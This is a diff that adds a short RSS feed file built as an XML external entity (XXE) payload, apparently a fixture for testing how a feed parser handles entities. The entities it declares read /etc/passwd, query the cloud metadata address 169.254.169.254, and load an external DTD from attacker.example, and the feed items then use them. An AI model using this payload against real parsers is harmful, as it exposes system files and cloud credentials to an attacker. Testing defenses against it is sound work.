@@ -1,0 +1,9 @@
+<?xml version="1.0"?>
+<!DOCTYPE rss [
+  <!ENTITY file SYSTEM "file:///etc/passwd">
+  <!ENTITY remote SYSTEM "http://169.254.169.254/latest/meta-data/">
+  <!ENTITY % param SYSTEM "http://attacker.example/evil.dtd">
+  %param;
+]>
+<rss version="2.0"><channel><title>xxe</title><link>https://xxe.example.org/</link><description>x</description>
+<item><title>&file;</title><description>&remote;</description><guid>xxe</guid></item></channel></rss>
